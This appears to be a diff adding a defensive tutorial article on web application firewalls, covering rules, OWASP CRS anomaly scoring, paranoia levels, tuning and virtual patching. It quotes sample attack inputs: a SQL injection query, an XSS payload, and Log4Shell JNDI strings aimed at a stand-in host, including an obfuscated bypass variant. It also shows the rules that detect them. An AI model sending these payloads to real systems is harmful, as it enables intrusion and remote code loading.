@@ -1,0 +1,209 @@
+export const metadata = {
+  title: 'Web Application Firewall (WAF)',
+  date: '2026-12-18',
+  excerpt: 'How a web application firewall protects a web app: what it sees that a network firewall can\'t, where it runs, how rules and anomaly scoring decide what to block, false positives and tuning with the OWASP Core Rule Set, virtual patching, and the attacks a WAF can\'t stop.',
+  tags: ['Web', 'Security'],
+};
+
+# Web Application Firewall (WAF)
+
+A network firewall decides who can connect: which IP addresses, on which ports. Once it lets HTTPS traffic through to a web server, it can't tell a customer searching for shoes from an attacker sending SQL injection. Both are valid connections to port 443.
+
+A web application firewall (WAF) works at a different level. It reads each HTTP request, including the URL, headers, cookies, and body, and blocks the ones that look like attacks before they reach the application. That makes it a useful defense against the OWASP Top 10 risks that leave a trace in the request, like injection, and little help against the ones that don't, like broken access control.
+
+This article covers what a WAF does, where it runs, how it decides what to block, false positives and tuning, virtual patching, and the attacks a WAF can't stop. It builds on [Proxy: Forward Proxy and Reverse Proxy](/articles/web-proxy), since most WAFs work as a reverse proxy.
+
+```mermaid
+mindmap
+    root((WAF))
+        What a WAF Does
+        Where It Runs
+            Cloud Service
+            Proxy or Web Server Module
+            Appliance
+        How It Decides
+            Rules
+            Anomaly Scoring
+            Paranoia Levels
+        False Positives and Tuning
+        Virtual Patching
+        What It Can't Stop
+        Common Misconceptions
+```
+
+---
+
+## What a WAF Does
+
+A WAF sits between clients and a web application and sees every request in full. Here's one a network firewall would pass without a second look:
+
+```text
+GET /search?q=1'+OR+'1'='1 HTTP/1.1
+Host: shop.example.com
+```
+
+To a network firewall, this is an ordinary connection to port 443. A WAF decodes the query string, sees that the `q` parameter contains SQL syntax, and returns 403 Forbidden before the application ever runs a query.
+
+| | Network Firewall | WAF |
+| :--- | :--- | :--- |
+| Works at | Network and transport layers (3 and 4) | Application layer (7) |
+| Looks at | IP addresses, ports, protocols | URLs, headers, cookies, request bodies |
+| Typical rule | Allow port 443 from anywhere | Block parameters that contain SQL injection |
+| Stops | Connections that shouldn't exist | Requests that look like attacks |
+
+[The OSI Model: A Framework for Network Communication](/articles/network-osi) explains the layers.
+
+Teams put a WAF in front of an application for three main reasons:
+
+- Defense in depth. Even well-written code has bugs. A WAF blocks many common attacks, including the automated scans that hit every public site, before they reach that code
+- Time. When a new vulnerability is announced, a WAF rule can block attacks on it within hours, while the real fix may take days or weeks to ship
+- Compliance. Since March 31, 2025, PCI DSS, the security standard for businesses that handle payment cards, has required public-facing web applications to sit behind an automated solution that detects and prevents web-based attacks. A WAF is the usual way to meet it
+
+---
+
+## Where It Runs
+
+A WAF has to see requests before the application does, so it sits in the request path, usually as a reverse proxy. It can run in three kinds of places:
+
+- A cloud service. Cloudflare, AWS WAF, Azure Web Application Firewall, and others run the WAF on their own network. Traffic reaches the provider first, and only clean requests are forwarded to your servers. Setup is quick and the provider keeps the rules up to date, but your traffic is decrypted on someone else's infrastructure
+- A module in your own proxy or web server. ModSecurity, an open-source WAF engine started in 2002 and now an OWASP project, runs inside Nginx or Apache. Coraza, another OWASP project, does the same job in Go and reads the same rules. You control everything, and you maintain everything
+- An appliance. Some companies run a dedicated WAF, as hardware or a virtual machine, in front of the web servers in their own data center
+
+Wherever it runs, the WAF has to terminate TLS, or receive the traffic after it's decrypted. A WAF that only sees encrypted bytes can't read the requests.
+
+---
+
+## How It Decides
+
+Most WAF rules describe what attacks look like and block anything that matches. This is the negative security model, a blocklist. The positive security model, an allowlist, works the other way: it describes what valid requests look like and blocks everything else. For an API described by an OpenAPI schema, for example, a WAF can reject any request with unknown fields or values of the wrong type. An allowlist catches attacks no rule has seen before, but it has to change every time the application does, so most deployments rely on a blocklist and add allowlists where traffic is predictable.
+
+### Rules
+
+ModSecurity and Coraza use a rule language called SecLang. This rule blocks any request with a parameter that libinjection, a SQL injection detection library, flags as SQL injection:
+
+```text
+SecRule ARGS "@detectSQLi" \
+    "id:10002,phase:2,deny,status:403,log,msg:'SQL injection'"
+```
+
+It reads as: inspect every request parameter (`ARGS`), test each one with libinjection (`@detectSQLi`), and on a match, deny the request with a 403 and log it. `phase:2` runs the rule after the request body has been read, so form fields are checked too, not just the query string.
+
+Writing a complete rule set yourself isn't realistic. Most ModSecurity and Coraza deployments, and some cloud WAFs, use the OWASP Core Rule Set (CRS), an open-source set of rules for SQL injection, cross-site scripting, path traversal, remote code execution, and more.
+
+### Anomaly Scoring
+
+CRS doesn't block on the first match. Each matching rule adds points to the request's anomaly score, based on the rule's severity:
+
+| Severity | Points |
+| :--- | :--- |
+| Critical | 5 |
+| Error | 4 |
+| Warning | 3 |
+| Notice | 2 |
+
+After all the request rules have run, CRS compares the total to a threshold, 5 by default, and blocks the request if the score reaches it. One critical match is enough. The SQL injection request from earlier scores exactly that:
+
+| Rule | Message | Effect |
+| :--- | :--- | :--- |
+| 942100 | SQL Injection Attack Detected via libinjection | +5 |
+| 949110 | Inbound Anomaly Score Exceeded (Total Score: 5) | Blocked with 403 |
+
+A request that looks more like an attack scores higher. `<script>alert(1)</script>` in the same parameter matches four critical XSS rules and scores 20. Scoring also lets weak signals add up: a few rules that wouldn't justify a block on their own can reach the threshold together.
+
+### Paranoia Levels
+
+CRS has four paranoia levels. Each one adds rules on top of the level below, which catches more attacks and also flags more legitimate traffic:
+
+| Level | Meant For | False Positives |
+| :--- | :--- | :--- |
+| 1 (default) | A baseline for any site | Rare |
+| 2 | Sites with real user data, such as online shops | Some |
+| 3 | High-security sites, such as online banking | Many |
+| 4 | Sites willing to tune heavily | A lot |
+
+The extra rules come at a price. At level 2, this ordinary sentence is blocked as SQL injection, because "select a size from" looks like part of a query:
+
+> Please select a size from the list.
+
+So is a password like `Tr0ub4dor&;--x`, because `;--` looks like the end of one SQL statement followed by a comment. Both pass at level 1. Start at level 1, and raise it only if you're ready to tune what comes with it.
+
+---
+
+## False Positives and Tuning
+
+A false positive is a legitimate request the WAF mistakes for an attack. Every WAF has them, and they're a common reason WAFs end up switched off. A classic case is a content management system: an editor writes a post about XSS, the post includes `<script>alert(document.cookie)</script>` as an example, and saving it fails with a 403, because the request looks exactly like an attack.
+
+The fix isn't to turn off the XSS rules. It's to turn them off only where that content is expected. This rule exclusion, loaded before CRS, removes the XSS rules from one parameter on one path:
+
+```text
+SecRule REQUEST_URI "@beginsWith /admin/posts" \
+    "id:1001,phase:1,pass,nolog,\
+    ctl:ruleRemoveTargetByTag=attack-xss;ARGS:content"
+```
+
+The `content` field on `/admin/posts` is no longer checked for XSS, but the `title` field still is, and so is every other page. An exclusion is a hole in the WAF, so keep it as narrow as possible, and make sure the application handles that field safely on its own.
+
+A new WAF is usually rolled out in stages:
+
+1. Run in detection-only mode. With `SecRuleEngine DetectionOnly`, ModSecurity and Coraza log what they would have blocked and block nothing
+2. Review the logs against real traffic, and write narrow exclusions for the false positives
+3. Switch to blocking
+4. Keep watching. Applications change, and a new form field can trip rules nobody expected
+
+The CRS documentation suggests a variation: block from the start, but with a very high anomaly threshold, and lower it step by step to the default of 5. At first, only requests that match many rules are blocked.
+
+---
+
+## Virtual Patching
+
+When a vulnerability is announced, fixing it in the application can take days: finding every affected service, upgrading, testing, deploying. A virtual patch is a WAF rule that blocks requests exploiting the vulnerability, so the application is protected while the real fix is on its way.
+
+Log4Shell, in December 2021, is the textbook case. The exploit was a string like `${jndi:ldap://attacker.example/a}`, sent anywhere Log4j might log it, often the User-Agent header. WAF vendors shipped rules within hours. A naive rule looks like this:
+
+```text
+SecRule REQUEST_HEADERS "@contains ${jndi:" \
+    "id:10001,phase:1,deny,status:403,log,msg:'Log4Shell attempt'"
+```
+
+It catches the original payload. It misses `${${lower:j}ndi:ldap://attacker.example/a}`, which Log4j expands back into the same lookup, and attackers were sending variants like it within days. The CRS rule for Log4Shell looks for any `${` nested inside another lookup, not just the word `jndi`, and catches both.
+
+That's the limit of virtual patching: it blocks the exploits someone thought of. Use it to buy time, and still ship the fix.
+
+---
+
+## What a WAF Can't Stop
+
+A WAF only sees requests. When an attack looks like normal traffic, it can't tell the difference:
+
+| Attack | Why a WAF Misses It |
+| :--- | :--- |
+| Broken access control | `GET /api/orders/1043` from user 7 is a perfectly normal request. Only the application knows the order belongs to someone else. |
+| Business logic abuse | A bot that holds every seat in a theater sends valid requests, just too many of them. |
+| Logins with stolen passwords | Each request has a correct username and password. Rate limits and bot detection help, but the request itself is clean. |
+| Compromised dependencies | Malicious code in a library or build tool never arrives as an HTTP request. |
+| Payloads the WAF can't parse | If the WAF doesn't understand a format or encoding, it can't find an attack hidden in it. |
+
+The last row is a real gap. In 2022, researchers at Claroty found that SQL injection written with JSON operators, which most databases had supported for years, got past WAFs from Palo Alto Networks, AWS, Cloudflare, F5, and Imperva, because none of them parsed JSON syntax inside SQL. All five added support after the report.
+
+So a WAF is a layer, not a fix. The application still has to check permissions, use parameterized queries, and handle errors safely. The WAF catches some of what slips through, and buys time when something new comes along.
+
+---
+
+## Common Misconceptions
+
+| Common Misconception | What's Actually True |
+| :--- | :--- |
+| A WAF makes an application secure. | It reduces the risk from attacks that show up in requests, like injection. Access control and business logic flaws pass straight through. |
+| A network firewall already does this. | A network firewall filters by IP address and port. It can't read URLs, parameters, or request bodies. |
+| Once a WAF rule is in place, the vulnerability is fixed. | A virtual patch blocks known exploits. Attackers look for variants, so the real fix still has to ship. |
+| A higher paranoia level is always better. | Higher levels catch more attacks and block more legitimate traffic. Most sites should start at level 1. |
+| False positives mean the WAF should be turned off. | Narrow rule exclusions fix false positives and keep the rest of the protection. |
+| A WAF can inspect HTTPS traffic without any setup. | It has to terminate TLS, or receive decrypted traffic, to read requests at all. |
+
+---
+
+## Conclusion
+
+A web application firewall reads HTTP requests and blocks the ones that look like attacks, which a network firewall can't do. It usually runs as a reverse proxy, in the cloud or on your own servers, and most open-source setups use the OWASP Core Rule Set, which scores each request and blocks it when the total reaches a threshold.
+
+Running one well is mostly tuning: start in detection-only mode or with a high threshold, write narrow exclusions for false positives, and keep the paranoia level no higher than you can maintain. Use it to stop common attacks and to buy time when a new vulnerability lands, and keep fixing the application, because the attacks that hurt most often look like normal requests.
